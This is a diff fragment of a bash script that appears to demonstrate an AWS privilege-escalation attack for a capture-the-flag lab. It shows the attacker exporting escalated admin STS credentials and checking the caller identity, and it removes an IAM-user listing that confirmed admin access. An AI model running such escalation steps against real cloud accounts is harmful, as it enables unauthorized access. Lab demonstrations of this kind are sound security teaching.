@@ -263,8 +263,7 @@ echo -e "${GREEN}✓ Obtained full STS credentials for admin role (no session po
 echo "  Access Key ID: ${ESCALATED_AKID:0:10}..."
 echo ""
 
-# [OBSERVATION] Step 8: Verify admin access with escalated credentials
-echo -e "${YELLOW}Step 8: Verifying administrator access with escalated credentials${NC}"
+echo -e "${YELLOW}Step 8: Escalation will be proven by the CTF flag capture step${NC}"
 # Switch to escalated credentials
 export AWS_ACCESS_KEY_ID="$ESCALATED_AKID"
 export AWS_SECRET_ACCESS_KEY="$ESCALATED_SECRET"
@@ -274,16 +273,6 @@ export AWS_REGION=$AWS_REGION
 show_cmd "Attacker (admin role)" "aws sts get-caller-identity --query 'Arn' --output text"
 ESCALATED_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "Escalated identity: $ESCALATED_IDENTITY"
-
-echo "Attempting to list IAM users..."
-show_cmd "Attacker (admin role)" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    exit 1
-fi
 echo ""
 
 # [EXPLOIT] Step 9: Capture the CTF flag
